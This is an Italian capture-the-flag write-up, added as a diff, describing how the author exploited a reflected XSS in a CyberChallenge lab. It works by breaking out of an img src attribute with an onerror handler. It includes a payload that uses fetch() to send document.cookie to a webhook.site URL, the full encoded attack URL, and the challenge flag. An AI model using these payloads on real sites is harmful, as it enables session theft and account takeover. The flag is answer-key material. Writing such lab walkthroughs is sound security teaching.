@@ -1,0 +1,35 @@
+Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script>
+allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
+
+Ma vedo che non funziona, quindi provo comunque ad usare la vecchia vulnerabilità e provo a farmi una fetch:
+<script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>
+
+Ma ugualmente non funziona, faccio l'analisi della pagina quando eseguo la richiesta e vedo che il mio input viene inserito
+nelle virgolette di un tag <img src> HTML in questa posizione: <img src="[INPUT]"> allora ho pensato di chiudere il tag per poi
+scrivere il codice javascipt:
+"><script>alert(2)</script> ma in questo modo riesco ad uscire dalle virgolette ma rimango sempre dentro allo stesso tag HTML ma con
+il mio input rimanente HTML-encoded:
+<img src="" &gt;&lt;script&gt;alert(2)&lt;="" script&gt;"="">
+
+Allora poi faccio le mie ricerche e scopro che i tag HTML supportano gli "event handlers", ovvero attributi nativi che eseguono codice
+js quando si verifica una determinata condizione.
+
+Allora cerco di aggiungere l'handler "onerror" in modo che usando un link non valido per la ricerca dell'immagine che cerca di fare il tag
+scatti questo handler di errore eseguendo codice javascript arbitrario.
+
+Provo con un semplice alert (ovviamente per poter scrivere l'handler mi serve chiudere le virgolette del link e lascio chiuderle invece a lui)
+
+link-Non-Funzionante" onerror="alert(2)
+
+Mi appare l'alert e il tag HTML viene forgiato in questo modo: <img src="link-Non-Funzionante" onerror="alert(2)">
+
+A questo punto decido di procedere con l'attacco con la solita fetch, attenzione che al posto dei doppi apici ho usato gli apici singoli
+per evitare escaping.
+
+link-Non-Funzionante" onerror="fetch('https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/'+document.cookie)
+
+Inserisco quindi nel riquadro dell'admin l'URL generato:
+http://xss3.challs.cyberchallenge.it/?html=link-Non-Funzionante%22+onerror%3D%22fetch%28%27https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%2F%27%2Bdocument.cookie%29
+
+Con Cyberchef decodo la flag:
+CCIT%7Bc5b32a392ba56f4fa3c2e41fa6b89fb5%7D --> CCIT{c5b32a392ba56f4fa3c2e41fa6b89fb5}
